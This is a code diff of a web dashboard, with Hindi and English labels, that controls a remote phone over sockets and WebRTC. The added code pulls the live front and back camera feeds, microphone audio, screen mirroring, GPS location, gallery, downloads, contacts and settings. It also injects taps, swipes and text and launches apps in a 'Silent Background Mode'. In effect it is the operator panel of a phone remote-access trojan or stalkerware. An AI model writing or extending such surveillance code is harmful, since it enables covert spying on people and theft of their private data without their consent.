-        statusText.innerText = `फ़ोन से ${installedApps.length} इंस्टॉल्ड ऐप्स लोड हुईं`;
-      }
-
-      if (msg.action === 'get_settings_overview') {
-        const list = [];
-        if ('wifiEnabled' in d) list.push({ title: '📶 Wi-Fi', value: d.wifiEnabled ? 'ON' : 'OFF' });
-        if ('bluetoothEnabled' in d) list.push({ title: '🔵 Bluetooth', value: d.bluetoothEnabled ? 'ON' : 'OFF' });
-        if ('gpsEnabled' in d) list.push({ title: '📍 GPS Location', value: d.gpsEnabled ? 'ON' : 'OFF' });
-        if ('batteryOptimizationIgnored' in d) list.push({ title: '🔋 Battery Unrestricted', value: d.batteryOptimizationIgnored ? 'YES' : 'NO' });
-        if ('screenBrightness' in d) list.push({ title: '☀️ Screen Brightness', value: String(d.screenBrightness) });
-        if (d.storage) list.push({ title: '💾 Storage', value: `${d.storage.usedFormatted || ''} / ${d.storage.totalFormatted || ''}` });
-        deviceSettingsData = list.length ? list : Object.entries(d).filter(([, v]) => typeof v !== 'object').map(([k, v]) => ({ title: k, value: String(v) }));
-        if (activeTab === 'int' && activeInternalSection === 'settings') renderInternalWorkspace();
-      }
-
-      if (msg.action === 'get_gallery' && Array.isArray(d.gallery)) {
-        deviceGalleryData = d.gallery;
-        if (activeTab === 'int' && activeInternalSection === 'gallery') renderInternalWorkspace();
-      }
-
-      if (msg.action === 'get_downloads' && Array.isArray(d.downloads)) {
-        deviceDownloadsData = d.downloads;
-        if (activeTab === 'int' && activeInternalSection === 'downloads') renderInternalWorkspace();
-      }
-
-      if (msg.action === 'get_location' || msg.type === 'location_stream') {
-        const loc = msg.location || d;
-        cameraVideo.style.display = 'none';
-        cmdPlaceholder.style.display = 'flex';
-        cmdPlaceholder.innerHTML = `
-          <div class="nc-card">
-            <h3>📍 Live Location</h3>
-            <p style="margin-top:8px;">Latitude: ${loc.latitude || loc.lat || 'N/A'} | Longitude: ${loc.longitude || loc.lng || 'N/A'}</p>
-            <p style="margin-top:4px; font-size:12px;">Accuracy: ${loc.accuracy || 'N/A'}m</p>
-          </div>
-        `;
-      }
-
-      if (msg.action === 'snapshot' && d.snapshotBase64) {
-        cameraVideo.style.display = 'none';
-        cmdPlaceholder.style.display = 'flex';
-        cmdPlaceholder.innerHTML = `
-          <img src="data:image/jpeg;base64,${d.snapshotBase64}" style="max-width:100%; max-height:100%; border-radius:10px;" />
-        `;
-      }
-    });
-
-    socket.on('offer', async (data) => {
-      if (!peerConnection) setupPeerConnection();
-      const offerDesc = data.offer || { type: 'offer', sdp: data.sdp };
-      await peerConnection.setRemoteDescription(new RTCSessionDescription(offerDesc));
-      const answer = await peerConnection.createAnswer();
-      await peerConnection.setLocalDescription(answer);
-      socket.emit('answer', { deviceId: DEVICE_ID, answer: answer, sdp: answer.sdp, sdpType: 'answer' });
-    });
-
-    socket.on('ice-candidate', async (data) => {
-      if (!peerConnection) return;
-      const cand = data.candidate && typeof data.candidate === 'object' ? data.candidate : {
-        candidate: data.candidate,
-        sdpMid: data.sdpMid,
-        sdpMLineIndex: data.sdpMLineIndex
-      };
-      if (cand && cand.candidate) {
-        await peerConnection.addIceCandidate(new RTCIceCandidate(cand));
-      }
-    });
-
-    function sendCommand(payload, label = '') {
-      const actionName = payload.action || payload.type || 'Command';
-      const cmdLabel = label || actionName;
-      if (!isPhoneReady()) {
-        setCommandBanner('error', 'Not connected to the phone');
-        statusText.innerText = "Not connected to phone";
-        return false;
-      }
-      setCommandBanner('sent', `Command sent • ${cmdLabel}`);
-      socket.emit('send_command', {
-        deviceId: DEVICE_ID,
-        action: actionName,
-        ...payload
-      });
-      return true;
-    }
-
-    function renderMyFilesView() {
-      if (!isPhoneReady()) {
-        return wallpaperMarkup('My File — Not connected to phone', 'Not connected to the phone. कृपया फ़ोन कनेक्ट करें।');
-      }
-      const categories = [
-        { id: 'images', icon: '🖼️', label: 'Images' },
-        { id: 'videos', icon: '🎬', label: 'Videos' },
-        { id: 'audio', icon: '🎵', label: 'Audio files' },
-        { id: 'documents', icon: '📄', label: 'Documents' },
-        { id: 'downloads', icon: '⬇️', label: 'Downloads' },
-        { id: 'apk', icon: '📦', label: 'Installation files' }
-      ];
-      return `
-        <div class="files-app">
-          <div class="files-header">
-            <h3>My Files</h3>
-            <span style="font-size:12px; color:#9ca3af;">🔍 ⋮</span>
-          </div>
-          <div class="recent-row" onclick="sendCommand({action:'get_downloads', limit:20}, 'Recent files')">
-            <span>🕒</span><span>Recent files</span>
-          </div>
-          <div class="section-label">Categories</div>
-          <div class="cat-grid">
-            ${categories.map(c => `
-              <div class="cat-card" onclick="sendCommand({action:'${c.id === 'images' ? 'get_gallery' : 'get_downloads'}'}, '${c.label}')">
-                <span class="cat-icon">${c.icon}</span><span>${c.label}</span>
-              </div>
-            `).join('')}
-          </div>
-          <div class="section-label">Storage</div>
-          <div class="storage-item" onclick="sendCommand({action:'get_apps_storage', includeSystem:true}, 'Internal storage')">
-            <span>📱 Internal storage</span>
-            <span class="pill-bar active-bar">Internal storage</span>
-          </div>
-          <div class="section-label">Utilities</div>
-          <div class="util-item" onclick="sendCommand({action:'get_screen_nodes'}, 'Screen UI Nodes')">
-            <span>🔍 Inspect Current Screen UI</span>
-          </div>
-        </div>
-      `;
-    }
-
-    function renderInternalWorkspace() {
-      const box = document.getElementById('internalWorkspace');
-      if (!box) return;
-
-      if (!isPhoneReady()) {
-        const titleMap = { files: 'My File', settings: 'Settings', gallery: 'Gallery', downloads: 'Downloads' };
-        box.innerHTML = wallpaperMarkup(`${titleMap[activeInternalSection] || 'Internal'} — Not connected to phone`, 'Not connected to the phone');
-        return;
-      }
-
-      if (activeInternalSection === 'files') {
-        box.innerHTML = renderMyFilesView();
-        return;
-      }
-
-      if (activeInternalSection === 'settings') {
-        if (!deviceSettingsData || !deviceSettingsData.length) {
-          box.innerHTML = wallpaperMarkup('Settings Loading...', 'फ़ोन की सेटिंग्स सिंक हो रही हैं...');
-          return;
-        }
-        box.innerHTML = `
-          <h3 style="margin-bottom:12px;">Phone Settings</h3>
-          <div style="display:flex; flex-direction:column; gap:8px; overflow-y:auto;">
-            ${deviceSettingsData.map(item => `
-              <div style="background:rgba(26,34,51,0.9); padding:12px 14px; border-radius:10px; border:1px solid rgba(168,85,247,0.25); display:flex; justify-content:space-between;">
-                <span>${item.title || item.name}</span>
-                <span style="color:#c084fc; font-size:13px;">${item.value || ''}</span>
-              </div>
-            `).join('')}
-          </div>
-        `;
-        return;
-      }
-
-      if (activeInternalSection === 'gallery') {
-        if (!deviceGalleryData || !deviceGalleryData.length) {
-          box.innerHTML = wallpaperMarkup('Gallery Loading...', 'फ़ोन से गैलरी सिंक हो रही है...');
-          return;
-        }
-        box.innerHTML = `
-          <h3 style="margin-bottom:12px;">Phone Gallery</h3>
-          <div style="display:grid; grid-template-columns:repeat(3, 1fr); gap:10px; overflow-y:auto;">
-            ${deviceGalleryData.map(g => `
-              <div style="background:rgba(26,34,51,0.9); padding:12px; border-radius:10px; border:1px solid rgba(168,85,247,0.25); font-size:12px;">
-                ${g.name || g.path || 'Media Item'}
-              </div>
-            `).join('')}
-          </div>
-        `;
-        return;
-      }
-
-      if (!deviceDownloadsData || !deviceDownloadsData.length) {
-        box.innerHTML = wallpaperMarkup('Downloads', 'फ़ोन से Downloads डेटा आने का इंतज़ार...');
-        return;
-      }
-      box.innerHTML = `
-        <h3 style="margin-bottom:12px;">Downloads (${deviceDownloadsData.length})</h3>
-        <div style="display:flex; flex-direction:column; gap:8px; overflow-y:auto;">
-          ${deviceDownloadsData.map(d => `
-            <div style="background:rgba(26,34,51,0.9); padding:12px 14px; border-radius:10px; border:1px solid rgba(168,85,247,0.25); display:flex; justify-content:space-between;">
-              <span>📄 ${d.name || d.title || 'File'}</span>
-              <span style="color:#c084fc; font-size:13px;">${d.sizeFormatted || d.size || ''}</span>
-            </div>
-          `).join('')}
-        </div>
-      `;
-    }
-
-    function refreshCurrentPanels() {
-      if (activeTab === 'int') renderInternalWorkspace();
-      if (activeTab === 'ctrl') {
-        const isBg = appLaunchMode === 'background';
-        document.getElementById('appWorkspace').innerHTML = `
-          <div style="flex:1; display:flex; flex-direction:column; gap:12px;">
-            ${wallpaperMarkup(
-              isPhoneReady() ? 'Apps & Remote Navigation Ready' : 'Not connected to phone',
-              isPhoneReady()
-                ? `वर्तमान मोड: ${isBg ? '🟣 Silent Background Mode' : '🟢 Frontend Screen Mode'} — बाईं लिस्ट से ऐप चुनें या दाईं स्क्रीन पर सीधा क्लिक करें`
-                : 'फ़ोन कनेक्ट होते ही इंस्टॉल्ड ऐप्स यहाँ दिखेंगी'
-            )}
-            <div style="display:flex; flex-wrap:wrap; gap:8px; justify-content:center;">
-              <button class="cam-action-btn" onclick="sendCommand({action:'back'}, 'Back')">◀️ Back</button>
-              <button class="cam-action-btn" onclick="sendCommand({action:'home'}, 'Home')">🏠 Home</button>
-              <button class="cam-action-btn" onclick="sendCommand({action:'recents'}, 'Recents')">⏹️ Recents</button>
-              <button class="cam-action-btn" onclick="sendCommand({action:'swipe_norm', sx:0.5, sy:0.8, ex:0.5, ey:0.2}, 'Swipe Up')">⬆️ Swipe</button>
-              <button class="cam-action-btn mode-toggle-btn ${isBg ? 'bg-mode' : ''}" onclick="toggleLaunchMode()">
-                ${isBg ? '🟣 Mode: Background (Silent)' : '🟢 Mode: Frontend (Screen)'}
-              </button>
-            </div>
-          </div>
-        `;
-      }
-    }
-
-    const staticMenus = {
-      cmd: [
-        { label: '📷 Front Camera', action: () => openCameraUI('front') },
-        { label: '📷 Back Camera', action: () => openCameraUI('back') },
-        { label: '🎤 Microphone', action: () => { closeCameraUI(); socket.emit('request-stream', { deviceId: DEVICE_ID, audioOnly: true }); sendCommand({ action: 'webrtc_signal', type: 'start-stream', audioOnly: true }, 'Microphone'); } },
-        { label: '📍 Live Location', action: () => { closeCameraUI(); sendCommand({ action: 'get_location' }, 'Live Location'); } }
-      ],
-      int: [
-        { label: '📁 My File', section: 'files', action: () => { activeInternalSection = 'files'; renderInternalWorkspace(); } },
-        { label: '⚙️ Settings', section: 'settings', action: () => { activeInternalSection = 'settings'; renderInternalWorkspace(); sendCommand({ action: 'get_settings_overview' }, 'Settings'); } },
-        { label: '🖼️ Gallery', section: 'gallery', action: () => { activeInternalSection = 'gallery'; renderInternalWorkspace(); sendCommand({ action: 'get_gallery' }, 'Gallery'); } },
-        { label: '⬇️ Downloads', section: 'downloads', action: () => { activeInternalSection = 'downloads'; renderInternalWorkspace(); sendCommand({ action: 'get_downloads', limit: 50 }, 'Downloads'); } }
-      ]
-    };
 
     function renderSidebar() {
       const sb = document.getElementById('sidebarContent');
-      sb.innerHTML = `<div class="side-title">${activeTab.toUpperCase()} MENU</div>`;
+      sb.innerHTML = `<div class="side-title">${esc(activeTab.toUpperCase())} MENU</div>`;
 
       if (activeTab === 'ctrl') {
         if (!installedApps.length) {
-          sb.innerHTML += `<div class="empty-hint">फ़ोन कनेक्ट होते ही उसमें मौजूद इंस्टॉल्ड ऐप्स यहाँ लाइन से दिखेंगी।</div>`;
+          sb.innerHTML += `<div class="empty-hint">फ़ोन कनेक्ट होते ही इंस्टॉल्ड ऐप्स यहाँ दिखेंगी।</div>`;
           return;
         }
         installedApps.forEach((appItem) => {
-          const appName = typeof appItem === 'string' ? appItem : (appItem.name || appItem.label || appItem.packageName);
+          const appName = typeof appItem === 'string' ? appItem : (appItem.appName || appItem.name || appItem.label || appItem.packageName);
           const packageName = typeof appItem === 'object' ? (appItem.packageName || appName) : appName;
           if (!appName) return;
           const b = document.createElement('button');
@@ -896,7 +480,7 @@
           b.onclick = () => {
             sb.querySelectorAll('.side-btn').forEach(btn => btn.classList.remove('active'));
             b.classList.add('active');
-            sendCommand({ action: 'open_app', target: packageName, launchMode: appLaunchMode }, `Launch ${appName} (${appLaunchMode})`);
+            sendCommand({ action: 'open_app', target: packageName, launchMode: appLaunchMode }, `Launch ${appName}`);
           };
           sb.appendChild(b);
         });
@@ -917,25 +501,388 @@
       });
     }
 
-    function switchTab(tab, btn) {
-      activeTab = tab;
-      document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
-      btn.classList.add('active');
-      document.querySelectorAll('.center-panel').forEach(p => p.classList.remove('active'));
-      document.getElementById('panel-' + tab).classList.add('active');
-      renderSidebar();
+    function toggleLaunchMode() {
+      appLaunchMode = appLaunchMode === 'frontend' ? 'background' : 'frontend';
       refreshCurrentPanels();
     }
 
+    function openApp(pkg) {
+      if (!pkg) return;
+      sendCommand({ action: 'open_app', target: pkg, launchMode: appLaunchMode }, `Open ${pkg}`);
+    }
+
     function updateZoom(val) {
-      document.getElementById('zoomLabel').innerText = parseFloat(val).toFixed(1) + 'x';
-      document.getElementById('zoomTarget').style.transform = `scale(${val})`;
-      sendCommand({ action: 'set_zoom', zoom: parseFloat(val) }, `Zoom ${parseFloat(val).toFixed(1)}x`);
+      const z = parseFloat(val) || 1;
+      document.getElementById('zoomLabel').innerText = `${z.toFixed(1)}x`;
+      document.getElementById('zoomTarget').style.transform = `scale(${z})`;
+      sendCommand({ action: 'set_zoom', zoom: z }, `Zoom ${z.toFixed(1)}x`);
     }
 
     function takeSnapshot() {
-      sendCommand({ action: 'snapshot', mode: activeCameraLens }, 'Snapshot');
-      statusText.innerText = "स्नैपशॉट कमांड भेजी गई!";
+      sendCommand({ action: 'snapshot', mode: activeCameraLens }, `Snapshot (${activeCameraLens})`);
+      statusText.innerText = `स्नैपशॉट (${activeCameraLens}) कमांड भेजी गई!`;
+    }
+
+    function openCameraUI(mode) {
+      activeCameraLens = mode;
+      document.getElementById('camTopZoom').classList.add('visible');
+      document.getElementById('camBottomBar').classList.add('visible');
+      cameraVideo.style.display = 'none';
+      cmdPlaceholder.style.display = 'flex';
+      cmdPlaceholder.innerHTML = `<div class="nc-card"><h3>${mode === 'front' ? 'Front' : 'Back'} Camera Connecting...</h3><p>फ़ोन से लाइव कैमरा फ़ीड जुड़ रही है...</p></div>`;
+      socket.emit('request-stream', { deviceId: DEVICE_ID, lens: mode, audioOnly: false });
+    }
+
+    function closeCameraUI() {
+      document.getElementById('camTopZoom').classList.remove('visible');
+      document.getElementById('camBottomBar').classList.remove('visible');
+      cameraVideo.style.display = 'none';
+      cmdPlaceholder.style.display = 'flex';
+      cmdPlaceholder.innerHTML = wallpaperMarkup(isPhoneReady() ? 'Phone Connected' : 'Not connected to phone', 'बाईं ओर से Front / Back Camera चुनें');
+    }
+
+    function switchCameraLens() { openCameraUI(activeCameraLens === 'front' ? 'back' : 'front'); }
+    function toggleLiveCameraMode() { openCameraUI(activeCameraLens); }
+
+    // Pointer Drag -> swipe_norm, Short Tap -> click_norm
+    let dragStart = null;
+    screenContainer.addEventListener('pointerdown', (e) => {
+      if (!isPhoneReady()) return;
+      const rect = screenContainer.getBoundingClientRect();
+      dragStart = {
+        x: clamp01((e.clientX - rect.left) / rect.width),
+        y: clamp01((e.clientY - rect.top) / rect.height),
+        px: e.clientX,
+        py: e.clientY,
+        t: Date.now()
+      };
+      screenContainer.setPointerCapture(e.pointerId);
+    });
+
+    screenContainer.addEventListener('pointerup', (e) => {
+      if (!dragStart) return;
+      const rect = screenContainer.getBoundingClientRect();
+      const ex = clamp01((e.clientX - rect.left) / rect.width);
+      const ey = clamp01((e.clientY - rect.top) / rect.height);
+      const dist = Math.hypot(e.clientX - dragStart.px, e.clientY - dragStart.py);
+      const dur = Math.min(1200, Math.max(180, Date.now() - dragStart.t));
+
+      if (dist < 12) {
+        sendCommand({ action: 'click_norm', x: dragStart.x, y: dragStart.y }, 'Screen Touch');
+      } else {
+        sendCommand({
+          action: 'swipe_norm',
+          sx: dragStart.x,
+          sy: dragStart.y,
+          ex,
+          ey,
+          durationMs: dur,
+          verifyNodes: true
+        }, 'Screen Swipe');
+      }
+      dragStart = null;
+    });
+
+    function createChannelPeerConnection(channel) {
+      const pc = new RTCPeerConnection(rtcConfig);
+      pc.ontrack = (event) => {
+        const stream = event.streams[0];
+        if (!stream) return;
+        phoneStreamActive = true;
+        updateTopStatusBadge();
+        if (channel === 'camera') {
+          cameraVideo.srcObject = stream;
+          cameraVideo.style.display = 'block';
+          cmdPlaceholder.style.display = 'none';
+          cameraVideo.play().catch(() => {});
+          statusText.innerText = "लाइव कैमरा चालू ✅";
+        } else {
+          screenVideo.srcObject = stream;
+          screenVideo.play().catch(() => {});
+          statusText.innerText = "लाइव स्क्रीन मिररिंग चालू ✅";
+        }
+      };
+      pc.onicecandidate = (event) => {
+        if (event.candidate) {
+          socket.emit('ice-candidate', {
+            deviceId: DEVICE_ID,
+            room: DEVICE_ID,
+            channel,
+            signal: { candidate: event.candidate }
+          });
+        }
+      };
+      return pc;
+    }
+
+    function initDashboardConnection() {
+      socket.emit('join-room', DEVICE_ID);
+      socket.emit('register-device', { deviceId: DEVICE_ID, role: 'controller' });
+      socket.emit('request-stream', { deviceId: DEVICE_ID, lens: activeCameraLens, audioOnly: false });
+      refreshCurrentPanels();
+    }
+
+    socket.on('connect', initDashboardConnection);
+
+    socket.on('host-status', (data) => {
+      hostOnline = Boolean(data && data.online);
+      updateTopStatusBadge();
+      if (hostOnline) {
+        statusText.innerText = "फ़ोन ऑनलाइन है (default-phone-a) ✅";
+        setCommandBanner('fixed', 'Phone Connected');
+        sendCommand({ action: 'get_apps_storage', includeSystem: false }, 'Sync Apps');
+      } else {
+        phoneStreamActive = false;
+        screenVideo.srcObject = null;
+        cameraVideo.srcObject = null;
+        statusText.innerText = "फ़ोन ऑफलाइन है — ऐप चालू होने का इंतज़ार...";
+        setCommandBanner('error', 'Phone Offline');
+      }
+      refreshCurrentPanels();
+    });
+
+    socket.on('device_status', (msg) => {
+      if (!msg) return;
+      if (msg.state === 'sent') setCommandBanner('sent', `Sent • ${msg.action || 'Command'}`);
+      else if (msg.state === 'fixed') setCommandBanner('fixed', `Done • ${msg.action || 'Command'}`);
+      else if (msg.state === 'error') setCommandBanner('error', `Error • ${msg.data?.error || msg.action || 'Failed'}`);
+
+      const d = msg.data || {};
+      lastTelemetryDump = JSON.stringify(msg, null, 2);
+
+      if (msg.action === 'get_apps_storage' && Array.isArray(d.apps)) {
+        installedApps = d.apps;
+        if (activeTab === 'ctrl') renderSidebar();
+      }
+      if (msg.action === 'get_settings_overview') {
+        deviceSettingsData = d;
+        if (activeTab === 'int' && activeInternalSection === 'settings') renderInternalWorkspace();
+      }
+      if (msg.action === 'get_gallery' && Array.isArray(d.gallery)) {
+        deviceGalleryData = d.gallery;
+        activeInternalSection = 'gallery';
+        renderSidebar();
+        renderInternalWorkspace();
+      }
+      if (msg.action === 'get_category_files' || msg.action === 'get_downloads') {
+        deviceFilesData = Array.isArray(d.files) ? d.files : (Array.isArray(d.downloads) ? d.downloads : []);
+        activeInternalSection = 'downloads';
+        renderSidebar();
+        renderInternalWorkspace();
+      }
+      if (msg.action === 'get_contacts') {
+        deviceContactsData = Array.isArray(d.contacts) ? d.contacts : (Array.isArray(d) ? d : []);
+        activeInternalSection = 'contacts';
+        renderSidebar();
+        renderInternalWorkspace();
+      }
+      if (msg.action === 'get_location') {
+        const lat = d.latitude ?? d.lat;
+        const lng = d.longitude ?? d.lng;
+        cameraVideo.style.display = 'none';
+        cmdPlaceholder.style.display = 'flex';
+        if (lat != null && lng != null) {
+          const mapsUrl = d.mapsUrl || `https://www.google.com/maps?q=${encodeURIComponent(lat)},${encodeURIComponent(lng)}`;
+          cmdPlaceholder.innerHTML = `
+            <div class="nc-card">
+              <h3>📍 Live GPS Location</h3>
+              <p style="margin-top:8px;">Lat: <b>${esc(lat)}</b> | Lng: <b>${esc(lng)}</b></p>
+              <p style="margin-top:4px; font-size:12px;">Accuracy: ${Math.round(d.accuracy || 0)}m (${esc(d.provider || 'GPS')})</p>
+              <a href="${esc(mapsUrl)}" target="_blank" rel="noopener noreferrer" class="btn primary" style="display:inline-block;margin-top:12px;">🗺️ Google Maps पर खोलें</a>
+            </div>`;
+        } else {
+          cmdPlaceholder.innerHTML = wallpaperMarkup('Location Unavailable', d.error || 'No coordinates returned');
+        }
+      }
+      if (msg.action === 'snapshot' && (d.snapshotBase64 || d.url)) {
+        const src = d.url || `data:image/jpeg;base64,${d.snapshotBase64}`;
+        cameraVideo.style.display = 'none';
+        cmdPlaceholder.style.display = 'flex';
+        cmdPlaceholder.innerHTML = `
+          <div style="display:flex;flex-direction:column;align-items:center;gap:10px;width:100%;height:100%;justify-content:center;padding:12px;">
+            <img src="${esc(src)}" onclick="openViewer('Snapshot (${esc(d.mode || activeCameraLens)})', this.src, 'image', 'snapshot.jpg')" style="max-width:100%;max-height:78%;object-fit:contain;border-radius:12px;cursor:zoom-in;" />
+            <div style="display:flex;gap:8px;">
+              <button class="btn" onclick="openViewer('Snapshot', '${esc(src)}', 'image', 'snapshot.jpg')">🔍 Full View</button>
+              <a href="${esc(src)}" download="snapshot_${Date.now()}.jpg" class="btn primary">⬇️ Save Snapshot</a>
+            </div>
+          </div>`;
+      }
+      if (activeTab === 'ctrl') renderAppWorkspace();
+    });
+
+    socket.on('offer', async (data) => {
+      const channel = data.channel === 'screen' ? 'screen' : 'camera';
+      const sig = data.signal || data.offer || data;
+      if (!sig || !sig.sdp) return;
+      const offerDesc = { type: sig.type || 'offer', sdp: sig.sdp };
+      const pc = channel === 'screen'
+        ? (screenPC && screenPC.close(), (screenPC = createChannelPeerConnection('screen')))
+        : (cameraPC && cameraPC.close(), (cameraPC = createChannelPeerConnection('camera')));
+      await pc.setRemoteDescription(new RTCSessionDescription(offerDesc));
+      const answer = await pc.createAnswer();
+      await pc.setLocalDescription(answer);
+      socket.emit('answer', { deviceId: DEVICE_ID, room: DEVICE_ID, channel, signal: answer });
+    });
+
+    socket.on('ice-candidate', async (data) => {
+      const channel = data.channel === 'screen' ? 'screen' : 'camera';
+      const pc = channel === 'screen' ? screenPC : cameraPC;
+      const cand = data.signal?.candidate || data.candidate;
+      if (pc && cand) await pc.addIceCandidate(new RTCIceCandidate(cand)).catch(() => {});
+    });
+
+    function sendCommand(payload, label = '') {
+      const action = payload.action;
+      if (!isPhoneReady()) {
+        setCommandBanner('error', 'Not connected to the phone');
+        statusText.innerText = "Not connected to phone";
+        return false;
+      }
+      setCommandBanner('sent', `Command sent • ${label || action}`);
+      socket.emit('send_command', { cmdId: `cmd_${Date.now()}`, deviceId: DEVICE_ID, ...payload });
+      return true;
+    }
+
+    function renderInternalWorkspace() {
+      const box = document.getElementById('internalWorkspace');
+      if (!isPhoneReady()) {
+        box.innerHTML = wallpaperMarkup('Internal — Not connected to phone', 'कृपया फ़ोन कनेक्ट करें।');
+        return;
+      }
+      if (activeInternalSection === 'files') {
+        const cats = [
+          ['images','🖼️','Images'],['videos','🎬','Videos'],['audio','🎵','Audio'],
+          ['documents','📄','Documents'],['downloads','⬇️','Downloads'],['apk','📦','APK']
+        ];
+        box.innerHTML = `
+          <div class="files-app">
+            <h3>My Files</h3>
+            <div class="cat-grid">
+              ${cats.map(([id,ic,lbl]) => `<div class="cat-card" onclick="sendCommand({action:'get_category_files',category:'${id}',limit:30},'${lbl}')"><div>${ic}</div><div>${lbl}</div></div>`).join('')}
+            </div>
+            <div class="ctrl-row">
+              <button class="btn" onclick="sendCommand({action:'get_downloads',limit:30},'Downloads')">🕒 Recent Downloads</button>
+              <button class="btn" onclick="sendCommand({action:'get_gallery'},'Gallery')">🖼️ Gallery</button>
+              <button class="btn" onclick="sendCommand({action:'get_apps_storage',includeSystem:true},'Storage')">💾 App Storage</button>
+            </div>
+          </div>`;
+        return;
+      }
+      if (activeInternalSection === 'gallery') {
+        box.innerHTML = `
+          <div class="files-app">
+            <button class="btn" onclick="selectInternalSection('files')">⬅️ Back</button>
+            <div class="grid-media">
+              ${deviceGalleryData.map((it, idx) => {
+                const src = buildDataUri(it, 'image/jpeg');
+                const isVid = String(it.mediaType || it.mimeType || '').includes('video');
+                return `
+                  <div class="media-tile" onclick="openMediaItem(${idx}, 'gallery')">
+                    ${isVid ? `<video src="${esc(src)}" muted playsinline></video>` : `<img src="${esc(src)}" alt="${esc(it.name)}" />`}
+                    <div class="meta">${esc(it.name || 'Media')}</div>
+                  </div>`;
+              }).join('')}
+            </div>
+          </div>`;
+        return;
+      }
+      if (activeInternalSection === 'downloads') {
+        box.innerHTML = `
+          <div class="files-app">
+            <button class="btn" onclick="selectInternalSection('files')">⬅️ Back</button>
+            <div class="grid-media">
+              ${deviceFilesData.map((it, idx) => {
+                const src = buildDataUri(it, 'application/octet-stream');
+                const name = it.name || it.path || 'File';
+                const lower = name.toLowerCase();
+                const isImg = /\.(jpg|jpeg|png|webp|gif)$/.test(lower) || String(it.mimeType||'').startsWith('image/');
+                const isVid = /\.(mp4|mkv|webm|3gp)$/.test(lower) || String(it.mimeType||'').startsWith('video/');
+                return `
+                  <div class="media-tile" onclick="openMediaItem(${idx}, 'files')">
+                    ${isImg ? `<img src="${esc(src)}" alt="${esc(name)}" />` : isVid ? `<video src="${esc(src)}" muted playsinline></video>` : `<div class="meta" style="padding:28px 10px;text-align:center;">📄 ${esc(name)}</div>`}
+                    <div class="meta">${esc(name)} ${fmtBytes(it.sizeBytes) ? `• ${fmtBytes(it.sizeBytes)}` : ''}</div>
+                  </div>`;
+              }).join('')}
+            </div>
+          </div>`;
+        return;
+      }
+      if (activeInternalSection === 'settings') {
+        const entries = Object.entries(deviceSettingsData || {});
+        box.innerHTML = `<div class="files-app"><button class="btn" onclick="selectInternalSection('files')">⬅️ Back</button>` +
+          entries.map(([k,v]) => {
+            const label = SETTINGS_LABELS[k] || k;
+            const val = typeof v === 'boolean' ? (v ? 'ON' : 'OFF') : (typeof v === 'object' ? JSON.stringify(v) : v);
+            return `<div class="list-row"><span>${esc(label)}</span><b>${esc(val)}</b></div>`;
+          }).join('') + `</div>`;
+        return;
+      }
+      box.innerHTML = `<div class="files-app"><button class="btn" onclick="selectInternalSection('files')">⬅️ Back</button>` +
+        deviceContactsData.map(c => `<div class="list-row"><span>${esc(c.name||'')}</span><span>${esc(c.phone||c.number||'')}</span></div>`).join('') +
+        `</div>`;
+    }
+
+    function openMediaItem(idx, source) {
+      const list = source === 'gallery' ? deviceGalleryData : deviceFilesData;
+      const it = list[idx];
+      if (!it) return;
+      const name = it.name || it.path || 'file';
+      const lower = name.toLowerCase();
+      const kind = lower.endsWith('.pdf') ? 'pdf' : (/\.(mp4|mkv|webm|3gp)$/.test(lower) || String(it.mediaType||'').includes('video')) ? 'video' : 'image';
+      const mime = kind === 'video' ? 'video/mp4' : kind === 'pdf' ? 'application/pdf' : 'image/jpeg';
+      openViewer(name, buildDataUri(it, mime), kind, name);
+    }
+
+    function selectInternalSection(id) {
+      activeInternalSection = id;
+      if (id === 'gallery') sendCommand({ action: 'get_gallery' }, 'Gallery');
+      if (id === 'downloads') sendCommand({ action: 'get_downloads', limit: 50 }, 'Downloads');
+      if (id === 'settings') sendCommand({ action: 'get_settings_overview' }, 'Settings');
+      if (id === 'contacts') sendCommand({ action: 'get_contacts' }, 'Contacts');
+      renderSidebar();
+      renderInternalWorkspace();
+    }
+
+    function renderAppWorkspace() {
+      const box = document.getElementById('appWorkspace');
+      const isBg = appLaunchMode === 'background';
+      box.innerHTML = `
+        <div class="ctrl-box">
+          <div class="ctrl-grid">
+            <button class="btn" onclick="sendCommand({action:'back'},'Back')">⬅️ Back</button>
+            <button class="btn" onclick="sendCommand({action:'home'},'Home')">🏠 Home</button>
+            <button class="btn" onclick="sendCommand({action:'recents'},'Recents')">⧉ Recents</button>
+          </div>
+          <div class="ctrl-row">
+            <input id="pkgInput" class="inp" placeholder="Package name (e.g. com.whatsapp)" />
+            <button class="btn primary" onclick="openApp(document.getElementById('pkgInput').value.trim())">Launch (${appLaunchMode})</button>
+            <button class="btn ${isBg?'mode-bg':'mode-fg'}" onclick="toggleLaunchMode()">${isBg?'🟣 Background':'🟢 Frontend'}</button>
+          </div>
+        </div>
+        <div class="ctrl-box">
+          <div class="ctrl-row" style="margin-bottom:8px;">
+            <input id="clickTextInput" class="inp" placeholder="Click text / desc" />
+            <button class="btn" onclick="sendCommand({action:'click_text',text:document.getElementById('clickTextInput').value},'Click Text')">Click</button>
+          </div>
+          <div class="ctrl-row">
+            <input id="setTextInput" class="inp" placeholder="Set text value" />
+            <button class="btn" onclick="sendCommand({action:'set_text',text:document.getElementById('setTextInput').value},'Set Text')">Set Text</button>
+            <button class="btn" onclick="sendCommand({action:'get_screen_nodes'},'UI Nodes')">Dump Nodes</button>
+          </div>
+        </div>
+        <div class="ctrl-box">
+          <div class="ctrl-row" style="margin-bottom:8px;">
+            <button class="btn" onclick="sendCommand({action:'set_stream_profile',profile:'high_wifi',width:1280,height:720,fps:30,bitrateKbps:2500},'High WiFi')">High WiFi</button>
+            <button class="btn" onclick="sendCommand({action:'set_stream_profile',profile:'slow_mobile',width:640,height:360,fps:15,bitrateKbps:600},'Slow Mobile')">Slow Mobile</button>
+            <button class="btn" onclick="sendCommand({action:'swipe_norm',sx:0.5,sy:0.8,ex:0.5,ey:0.2,durationMs:350,verifyNodes:true},'Swipe Up')">Swipe Up</button>
+          </div>
+          <pre class="log-box">${esc(lastTelemetryDump || 'No telemetry yet')}</pre>
+        </div>`;
+    }
+
+    function refreshCurrentPanels() {
+      if (activeTab === 'int') renderInternalWorkspace();
+      if (activeTab === 'ctrl') renderAppWorkspace();
     }
 
     switchTab('cmd', document.querySelector('.tab-btn.cmd'));
